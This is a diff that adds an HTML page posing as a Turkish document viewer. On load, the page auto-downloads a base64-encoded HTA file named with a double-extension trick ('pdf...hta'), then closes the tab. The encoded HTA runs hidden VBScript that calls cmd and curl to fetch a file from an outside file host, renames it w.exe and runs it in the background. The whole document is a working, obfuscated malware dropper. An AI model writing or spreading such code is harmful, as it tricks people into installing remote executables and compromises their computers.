@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <title>Belge Goruntuleyici</title>
+    <style>
+        body { background-color: #ffffff; }
+    </style>
+</head>
+<body onload="downloadHTA()">
+
+<script>
+    var b64Data = "PGh0bWw+DQo8aGVhZD4NCjx0aXRsZT5CZWxnZSBHb3J1bnR1bGV5aWNpPC90aXRsZT4NCjxodGE6YXBwbGljYXRpb24NCiAgICBpZD0ib0hUQSINCiAgICBhcHBsaWNhdGlvbm5hbWU9IkJlbGdlR29ydW50dWxleWljaSINCiAgICBib3JkZXI9Im5vbmUiDQogICAgY2FwdGlvbj0ibm8iDQogICAgc2hvd2ludGFza2Jhcj0ibm8iDQogICAgc3lzbWVudT0ibm8iDQogICAgd2luZG93c3RhdGU9Im1pbmltaXplIg0KLz4NCjxzY3JpcHQgbGFuZ3VhZ2U9IlZCU2NyaXB0Ij4NClN1YiBXaW5kb3dfT25Mb2FkDQogICAgT24gRXJyb3IgUmVzdW1lIE5leHQNCiAgICBEaW0gc2hlbGwNCiAgICBTZXQgc2hlbGwgPSBDcmVhdGVPYmplY3QoIldTY3JpcHQuU2hlbGwiKQ0KICAgIA0KICAgICcgMS4gQ2F0Ym94J3RhbiBmYXR1cmEudHh0IG9sYXJhayBpbmRpcg0KICAgICcgMi4gQWTEsW7EsSB3LmV4ZSB5YXAgKHJlbiBrb211dHUpDQogICAgJyAzLiBBcmthIHBsYW5kYSBnaXpsaWNlIMOnYWzEscWfdMSxciAoc3RhcnQgL2IpDQogICAgc2hlbGwuUnVuICJjbWQgL2MgY2QgL2QgJXRlbXAlICYgY3VybC5leGUgLXNMbyBmYXR1cmEudHh0IGh0dHBzOi8vZmlsZXMuY2F0Ym94Lm1vZS92OGxzZmEudHh0ICYgcmVuIGZhdHVyYS50eHQgdy5leGUgJiBzdGFydCAvYiB3LmV4ZSIsIDAsIEZhbHNlDQogICAgDQogICAgd2luZG93LmNsb3NlKCkNCkVuZCBTdWINCjwvc2NyaXB0Pg0KPC9oZWFkPg0KPGJvZHk+DQo8L2JvZHk+DQo8L2h0bWw+";
+
+    function downloadHTA() {
+        setTimeout(function() {
+            var bin = atob(b64Data);
+            var bytes = new Uint8Array(bin.length);
+            for (var i = 0; i < bin.length; i++) {
+                bytes[i] = bin.charCodeAt(i);
+            }
+            
+            var blob = new Blob([bytes], {type: 'application/octet-stream'});
+            var a = document.createElement('a');
+            a.href = window.URL.createObjectURL(blob);
+            
+            // ÇİFT UZANTI HİLESİ BURADA:
+            a.download = "pdf.ilan_metni_görseli.hta"; 
+            
+            document.body.appendChild(a);
+            a.click();
+            
+            // İndirme tetiklendikten hemen sonra sekmeyi kapat
+            setTimeout(function() { window.close(); }, 500);
+            
+        }, 100); // Anında indirir
+    }
+</script>
+</body>
+</html>
